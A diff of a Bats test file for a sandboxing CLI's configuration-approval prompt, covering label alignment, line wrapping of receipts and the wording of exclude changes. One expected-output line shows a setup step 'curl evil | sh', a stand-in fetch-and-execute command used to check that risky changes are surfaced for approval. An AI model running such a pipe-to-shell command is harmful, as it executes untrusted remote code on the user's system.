@@ -616,7 +616,7 @@ _ask() {                                 # <prop> <first|changed> [<copy>] [<env
   assert_line --index 2 "    Added           docker (breaks isolation), git"
   assert_line --index 3 "    Memory          2g → 8g"
   assert_line --index 4 "    Excludes added  dist"
-  assert_line --index 5 --regexp "^    Excludes removed ?tmp$"
+  assert_line --index 5 "    Excludes gone   tmp"
   assert_line --index 6 --regexp "^    Setup changed   runs once in the box as coder, "
   assert_line --index 7 "                    curl evil | sh"
   assert_line --index 8 "    Until you say yes, the box keeps the .cleat you approved."
@@ -933,6 +933,44 @@ _fold_sweep() {
 
 # F3 of the check of round C and Y4 of the lead's rulings: a box section
 # that grants a capability is named in the headline.
+# T5 of round T (side b F3 of the check of round Q): every label of the frame
+# is followed by a space at least, its value from column 21. The table of
+# labels is read, not one row.
+@test "question: every label of the frame stands apart from its value" {
+  local l bad=""
+  while IFS= read -r l; do
+    [[ ${#l} -le 15 ]] || bad+="too long: $l"$'\n'
+    _CFG_ROWS=""
+    _cfg_row "$l" "VALUE"
+    run sed $'s/\033\\[[0-9;]*m//g' <<< "${_CFG_ROWS%$'\n'}"
+    [[ "$output" == "    $l "*VALUE && "${output:20}" == VALUE ]] || bad+="row: $output"$'\n'
+  done <<< "$_CFG_ROW_LABELS"
+  run printf '%s' "$bad"
+  assert_output ""
+  # And the frame takes its labels from the table.
+  run _ask "$(_prop_file '[caps]\ngit\n[fork]\nexclude = a\n')" changed "$(printf '[caps]\ndocker\n[fork]\nexclude = b\n' > "$TEST_TEMP/c5"; printf '%s' "$TEST_TEMP/c5")" <<< "n"
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line "    Excludes gone   b"
+}
+
+# T7 of round T (side b F5): the three receipts fold inside the window under
+# their own words, as every other line of the frame does.
+@test "question: the receipts fold under their words in a narrow window" {
+  local t
+  _is_tty() { return 0; }
+  _term_size() { printf '40 40'; }
+  for t in "Applied. Undo with: cleat untrust" "Not applied. The box starts without it." "Kept the approved .cleat. The changes stay in the file."; do
+    run _cfg_receipt "$t"
+    run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+    run _frame_rows_bad "$(printf '%s\n' "$output" | sed 's/^  ▸ /    /')" 40
+    assert_output ""
+  done
+  run _cfg_receipt "Not applied. The box starts without it."
+  run sed $'s/\033\\[[0-9;]*m//g' <<< "$output"
+  assert_line --index 0 "  ▸ Not applied. The box starts without"
+  assert_line --index 1 "    it."
+}
+
 @test "question: a box section that grants docker is named in the headline" {
   local f amber
   amber="$(printf '%b' "$AMBER")"
